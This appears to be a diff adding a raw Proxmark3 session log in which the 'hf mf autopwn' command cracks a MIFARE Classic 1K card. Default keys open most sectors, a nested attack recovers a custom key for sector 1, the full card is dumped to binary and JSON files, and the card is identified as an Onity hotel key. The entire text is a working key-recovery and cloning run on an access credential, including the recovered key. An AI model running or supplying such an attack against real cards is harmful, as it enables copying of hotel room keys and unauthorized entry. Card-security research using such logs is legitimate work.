@@ -1,0 +1,86 @@
+[+] loaded `/Users/cindersocket/.proxmark3/preferences.json`
+[+] execute command from commandline: hf mf autopwn --1k -s 0 -a -k FFFFFFFFFFFF --suffix capture21
+
+[+] Using UART port /dev/cu.usbmodem1101
+[+] Communicating with PM3 over USB-CDC
+[+] Max frame size: 624 bytes
+[+] Emulator memory: 8192 bytes
+[usb|script] pm3 --> hf mf autopwn --1k -s 0 -a -k FFFFFFFFFFFF --suffix capture21
+
+[+] loaded 13 user keys
+[+] loaded 64 hardcoded keys
+[=] Running strategy 1
+[=] Running strategy 2
+[+] Target sector   0 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   0 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   2 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   2 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   3 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   3 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   4 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   4 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   5 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   5 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   6 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   6 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   7 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   7 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   8 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   8 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   9 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   9 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  10 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  10 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  11 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  11 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  12 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  12 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  13 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  13 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  14 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  14 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  15 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  15 key type B -- found valid key [ FFFFFFFFFFFF ]
+
+[+] Found 1 key candidate 
+[+] Target block    4 key type A -- found valid key [ 8A19D40CF2B5 ]
+[+] Target sector   1 key type A -- found valid key [ 8A19D40CF2B5 ]
+[+] Target sector   1 key type B -- found valid key [ 8A19D40CF2B5 ]
+
+[+] -----+-----+--------------+---+--------------+----
+[+]  Sec | Blk | key A        |res| key B        |res
+[+] -----+-----+--------------+---+--------------+----
+[+]  000 | 003 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  001 | 007 | 8A19D40CF2B5 | N | 8A19D40CF2B5 | R 
+[+]  002 | 011 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  003 | 015 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  004 | 019 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  005 | 023 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  006 | 027 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  007 | 031 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  008 | 035 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  009 | 039 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  010 | 043 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  011 | 047 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  012 | 051 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  013 | 055 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  014 | 059 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  015 | 063 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+] -----+-----+--------------+---+--------------+----
+[=] --  D:Dictionary / S:darkSide / U:User / R:Reused / N:Nested  --
+[=] --  H:Hardnested / C:statiCnested / A:keyA                    --
+
+
+[+] Generating binary key file
+[+] Found keys have been dumped to `/Users/cindersocket/hf-mf-44F967C7-key-capture21.bin`
+[=] --[ FFFFFFFFFFFF ]-- has been inserted for unknown keys where res is 0
+[=] Transferring keys to simulator memory ( ok )
+[=] Dumping card content to emulator memory (Cmd Error: 04 can occur)
+[+] Dumped 64 / 64 blocks ( ok )
+[=] downloading card content from emulator memory
+[+] Saved 1024 bytes to binary file `/Users/cindersocket/hf-mf-44F967C7-dump-capture21.bin`
+[+] Saved to json file /Users/cindersocket/hf-mf-44F967C7-dump-capture21.json
+[=] Autopwn execution time: 3.2s
+
+[=] --- Hotel key ----------------------------------------------
+[+] Vendor........... Onity
